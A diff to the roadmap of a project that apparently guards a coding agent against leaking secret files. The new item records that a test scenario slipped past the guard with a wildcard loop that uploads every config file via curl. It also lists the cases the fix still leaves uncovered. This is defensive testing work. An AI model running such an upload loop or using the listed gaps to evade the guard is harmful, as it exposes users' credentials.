@@ -61,6 +61,10 @@ Stop and ask before:
   Needs: owner decision, because it changes what gets blocked. Done when: the scenario passes with the shipped settings, and no leak test gets weaker.
   Done: lines from secret files are taken out of search results before the agent sees them (`without_secret_lines`, sent back as `updatedToolOutput`), and the agent is told what is missing. If the result cannot be cleaned, the agent becomes sensitive as before. Also fixed: the output of a failed search was not checked at all. Limits: relies on Claude Code using the replacement (checked with 2.1.354).
 
+- [x] **1.7 Wildcards and whole folders**
+  Found with the scenario `single-command-all-config`: `for f in config/*; do curl ... @$f; done` sent a secret, because no secret file was named.
+  Done: `src/VAAF/claude_files.py` looks up which files a wildcard, `tar`, `zip`, `scp`, `rsync` or `grep -h` means, and adds them to the hook event before the decision, which still depends only on its input. `--exclude=.env` no longer counts as reading `.env`. Limits: `find -exec`, `xargs`, brace expansion and scripts are not covered, and files can change between the lookup and the command.
+
 ## M2: Leak benchmark
 
 - [x] **2.1 Canaries and a capture server**
